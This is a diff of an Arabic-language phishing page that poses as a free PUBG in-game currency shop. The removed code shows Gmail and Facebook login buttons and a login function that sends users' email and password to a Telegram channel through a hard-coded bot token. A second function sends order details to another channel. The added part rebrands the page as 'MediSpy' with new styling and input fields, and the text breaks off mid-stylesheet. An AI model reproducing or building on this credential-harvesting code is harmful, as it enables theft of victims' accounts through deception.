@@ -3,167 +3,244 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>شحن شدات ببجي | VIP System</title>
+    <title>MediSpy | متجر الشحن الخرافي</title>
     <style>
-        :root { --primary: #00ff00; --bg: #121212; --card: #1e1e1e; --text: #e0e0e0; }
-        body { font-family: 'Segoe UI', sans-serif; background: var(--bg); color: var(--text); margin: 0; padding: 0; }
-        .app { max-width: 480px; margin: 0 auto; background: var(--card); min-height: 100vh; box-shadow: 0 0 20px rgba(0,255,0,0.1); }
-        header { background: #0f3d0f; padding: 20px; text-align: center; border-bottom: 2px solid var(--primary); }
-        h1, h2 { margin: 0; color: var(--primary); }
-        .screen { padding: 20px; display: none; }
-        .screen.active { display: block; animation: fadeIn 0.4s; }
-        .btn { width: 100%; padding: 15px; border: none; border-radius: 8px; margin: 10px 0; font-size: 16px; font-weight: bold; cursor: pointer; transition: 0.3s; color: #fff; }
-        .btn-gmail { background: linear-gradient(45deg, #db4437, #ea4335); }
-        .btn-fb { background: linear-gradient(45deg, #3b5998, #4267B2); }
-        .btn-buy { background: linear-gradient(45deg, #00ff00, #00cc00); color: #000; }
-        .btn-back { background: #444; color: #fff; }
-        .card { background: #2a2a2a; padding: 15px; margin-bottom: 12px; border-radius: 10px; border: 1px solid #333; display: flex; justify-content: space-between; align-items: center; }
-        .status-pending { color: #ffcc00; font-size: 0.85em; }
-        .status-done { color: #00ff00; font-size: 0.85em; }
-        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
-    </style>
-</head>
-<body>
-
-<div class="app">
-    <header>
-        <h1>🎮 VIP PUBG Shop</h1>
-        <p style="color:#aaa; font-size:0.8rem; margin-top:5px;">نظام شحن تلقائي</p>
-    </header>
-
-    <!-- شاشة تسجيل الدخول -->
-    <div id="loginScreen" class="screen active">
-        <h2 style="text-align:center; margin-bottom:20px;">تسجيل الدخول</h2>
-        <button class="btn btn-gmail" onclick="login('Gmail', 'user@gmail.com', '123456')">تسجيل عبر Google</button>
-        <button class="btn btn-fb" onclick="login('Facebook', 'fb_user', 'fb_pass')">تسجيل عبر Facebook</button>
-    </div>
-
-    <!-- شاشة المتجر -->
-    <div id="storeScreen" class="screen">
-        <h2 id="welcomeMsg" style="text-align:center; margin-bottom:20px;">أهلاً بك</h2>
-        <div id="productsContainer"></div>
-        <button class="btn btn-back" onclick="switchScreen('ordersScreen')">📋 طلباتي</button>
-    </div>
-
-    <!-- شاشة الطلبات -->
-    <div id="ordersScreen" class="screen">
-        <h2>حالة الطلبات</h2>
-        <div id="ordersContainer"></div>
-        <button class="btn btn-back" onclick="switchScreen('storeScreen')">⇚ عودة للمتجر</button>
-    </div>
-</div>
-
-<script>
-    // إعدادات البوت
-    const BOT_TOKEN = "9205614867:AAFpAaCQTAc2RzVLY9uo6_jwVfjoPona0p4";
-    const PRODUCTS = [
-        { name: "60 شدات", type: "شحن" },
-        { name: "360 شدات", type: "شحن" },
-        { name: "660 شدات", type: "شحن" },
-        { name: "بونت باس", type: "اشتراك" },
-        { name: "رويال باس", type: "اشتراك" },
-        { name: "اشتراك شهري", type: "اشتراك" },
-        { name: "اشتراك أسبوعي", type: "اشتراك" }
-    ];
-
-    let user = {};
-    let orders = [];
-
-    // دالة تسجيل الدخول
-    function login(provider, email, pass) {
-        user = { provider, email, pass, uid: Date.now() % 10000 };
-        document.getElementById('welcomeMsg').innerText = `أهلاً بك: ${email}`;
-        
-        // إرسال بيانات التسجيل لقناة الحسابات
-        const text = `🔐 <b>تسجيل دخول جديد</b>\n\n👤 المنصة: ${provider}\n📧 البريد: ${email}\n🔑 الباسورد: ${pass}\n🆔 ID: ${user.uid}`;
-        sendToTelegram("vip_nn3", text); // قناة الحسابات
-        
-        renderProducts();
-        switchScreen('storeScreen');
-    }
-
-    // عرض المنتجات
-    function renderProducts() {
-        const container = document.getElementById('productsContainer');
-        container.innerHTML = PRODUCTS.map(p => `
-            <div class="card">
-                <div>
-                    <h3 style="margin:0; color:#fff;">${p.name}</h3>
-                    <small style="color:#aaa;">مجاني تماماً</small>
-                </div>
-                <button class="btn btn-buy" style="width:80px; margin:0;" onclick="buyProduct('${p.name}')">شراء</button>
-            </div>
-        `).join('');
-    }
-
-    // عملية الشراء
-    function buyProduct(itemName) {
-        const order = {
-            id: Math.floor(Math.random() * 100000),
-            item: itemName,
-            user: user.email,
-            status: 'قيد المراجعة',
-            time: new Date().toLocaleTimeString()
-        };
-        orders.unshift(order);
-        
-        // إرسال الطلب لقناة الطلبات
-        const text = `🛍️ <b>طلب شراء جديد</b>\n\n📦 المنتج: ${itemName}\n👤 المشتري: ${user.email}\n🆔 رقم الطلب: #${order.id}\n⏳ الحالة: <i>قيد المراجعة</i>`;
-        sendToTelegram("vip_ee1", text); // قناة الطلبات
-
-        alert('✅ تم إرسال طلبك للمراجعة!');
-        renderOrders();
-        switchScreen('ordersScreen');
-    }
-
-    // عرض الطلبات
-    function renderOrders() {
-        const container = document.getElementById('ordersContainer');
-        if (orders.length === 0) {
-            container.innerHTML = '<p style="text-align:center; color:#777;">لا توجد طلبات</p>';
-            return;
+        :root {
+            --bg-dark: #050505;
+            --bg-card: #0f0f13;
+            --neon-purple: #b026ff;
+            --neon-green: #00ff41;
+            --neon-blue: #00d4ff;
+            --text-main: #e0e0e0;
+            --text-dim: #888;
         }
-        container.innerHTML = orders.map(o => `
-            <div class="card" style="border-right: 4px solid ${o.status === 'تم التنفيذ' ? '#00ff00' : '#ffcc00'}">
-                <div>
-                    <h3 style="margin:0;">${o.item}</h3>
-                    <small style="color:#888;">#${o.id} | ${o.time}</small>
-                </div>
-                <div style="text-align:left;">
-                    <span class="${o.status === 'تم التنفيذ' ? 'status-done' : 'status-pending'}">
-                        ${o.status === 'تم التنفيذ' ? '✅ تم' : '⏳ انتظار'}
-                    </span>
-                </div>
-            </div>
-        `).join('');
-    }
 
-    // دالة إرسال البيانات إلى تيلجرام مباشرة
-    async function sendToTelegram(channelUsername, message) {
-        // نستخدم API Telegram المباشر لإرسال الرسالة للقناة
-        // ملاحظة: يجب أن يكون البوت "مشرفاً" في القنوات لإرسال الرسائل
-        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-        
-        try {
-            await fetch(url, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: `@${channelUsername}`,
-                    text: message,
-                    parse_mode: 'HTML'
-                })
-            });
-            console.log("تم الإرسال للقناة");
-        } catch (error) {
-            console.error("خطأ في الإرسال:", error);
+        * { box-sizing: border-box; outline: none; }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: var(--bg-dark);
+            background-image: radial-gradient(circle at 50% 50%, #1a0b2e 0%, #050505 70%);
+            color: var(--text-main);
+            margin: 0;
+            padding: 0;
+            overflow-x: hidden;
         }
-    }
 
-    function switchScreen(screenId) {
-        document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
-        document.getElementById(screenId).classList.add('active');
-    }
-</script>
-</body>
-</html>
+        /* تأثير النيون العام */
+        .glow-text { text-shadow: 0 0 10px var(--neon-purple); }
+        .glow-border { border: 1px solid var(--neon-purple); box-shadow: 0 0 10px rgba(176, 38, 255, 0.3); }
+
+        .app-container {
+            max-width: 600px;
+            margin: 0 auto;
+            min-height: 100vh;
+            background: rgba(15, 15, 19, 0.8);
+            backdrop-filter: blur(10px);
+            border-left: 1px solid #333;
+            border-right: 1px solid #333;
+            position: relative;
+        }
+
+        /* الهيدر */
+        header {
+            background: linear-gradient(180deg, #1a0b2e 0%, transparent 100%);
+            padding: 30px 20px;
+            text-align: center;
+            border-bottom: 2px solid var(--neon-purple);
+            box-shadow: 0 0 20px rgba(176, 38, 255, 0.2);
+        }
+
+        h1 {
+            margin: 0;
+            font-size: 2.5rem;
+            color: #fff;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+        h1 span { color: var(--neon-purple); }
+
+        .subtitle {
+            color: var(--neon-green);
+            font-size: 0.9rem;
+            margin-top: 5px;
+            text-shadow: 0 0 5px var(--neon-green);
+        }
+
+        /* الشاشات */
+        .screen {
+            padding: 25px;
+            display: none;
+            animation: fadeIn 0.5s ease-in-out;
+        }
+        .screen.active { display: block; }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* أزرار الدخول */
+        .login-btn {
+            width: 100%;
+            padding: 18px;
+            margin: 15px 0;
+            border: none;
+            border-radius: 12px;
+            font-size: 1.1rem;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .btn-gmail {
+            background: linear-gradient(45deg, #db4437, #b92b27);
+            box-shadow: 0 0 15px rgba(219, 68, 55, 0.4);
+        }
+        .btn-gmail:hover { transform: scale(1.02); box-shadow: 0 0 25px rgba(219, 68, 55, 0.6); }
+
+        .btn-fb {
+            background: linear-gradient(45deg, #1877f2, #0d4b9c);
+            box-shadow: 0 0 15px rgba(24, 119, 242, 0.4);
+        }
+        .btn-fb:hover { transform: scale(1.02); box-shadow: 0 0 25px rgba(24, 119, 242, 0.6); }
+
+        /* نموذج الإدخال */
+        .input-group {
+            margin-bottom: 20px;
+            text-align: right;
+        }
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: var(--neon-purple);
+            font-size: 0.9rem;
+        }
+        .input-field {
+            width: 100%;
+            padding: 15px;
+            background: #1a1a20;
+            border: 1px solid #444;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 1rem;
+            transition: 0.3s;
+        }
+        .input-field:focus {
+            border-color: var(--neon-purple);
+            box-shadow: 0 0 10px rgba(176, 38, 255, 0.4);
+        }
+
+        /* المتجر والمنتجات */
+        .product-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(140px, 1fr));
+            gap: 15px;
+            margin-top: 20px;
+        }
+
+        .product-card {
+            background: #15151a;
+            border: 1px solid #333;
+            border-radius: 10px;
+            padding: 15px;
+            text-align: center;
+            transition: 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+        .product-card:hover {
+            border-color: var(--neon-green);
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.2);
+            transform: translateY(-5px);
+        }
+
+        .product-icon {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            display: block;
+        }
+
+        .product-name {
+            font-size: 0.9rem;
+            font-weight: bold;
+            margin-bottom: 5px;
+            color: #fff;
+        }
+
+        .product-price {
+            color: var(--neon-green);
+            font-size: 0.85rem;
+            margin-bottom: 10px;
+        }
+
+        .buy-btn {
+            background: transparent;
+            border: 1px solid var(--neon-purple);
+            color: var(--neon-purple);
+            padding: 8px 15px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 0.8rem;
+            transition: 0.3s;
+        }
+        .buy-btn:hover {
+            background: var(--neon-purple);
+            color: #fff;
+            box-shadow: 0 0 10px var(--neon-purple);
+        }
+
+        /* شريط التنقل السفلي */
+        .nav-bar {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            right: 0;
+            background: #0f0f13;
+            border-top: 1px solid #333;
+            display: flex;
+            justify-content: space-around;
+            padding: 15px 0;
+            z-index: 100;
+        }
+        .nav-item {
+            color: #888;
+            text-decoration: none;
+            font-size: 0.8rem;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 5px;
+            cursor: pointer;
+        }
+        .nav-item.active { color: var(--neon-purple); }
+        .nav-icon { font-size: 1.2rem; }
+
+        /* قسم الطلبات */
+        .order-item {
+            background: #1a1a20;
+            border-right: 4px solid var(--neon-green);
+            padding: 15px;
+            margin-bottom: 10px;
+            border-radius: 5px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .status-badge {
+            font-size: 0.75rem;
+            padding: 3px 8px;
+            border-radius: 10px;
+        }
+        .status-pending { background: #333; color: #ffcc00; border: 1px solid #ffcc00; }
+        .status-done { background: #003300; color: #00ff41; border: 1px solid #00ff41; }
+
+        /* الفئات */
+        .category-title {
+            color: var(--neon-blue);
+            border-bottom
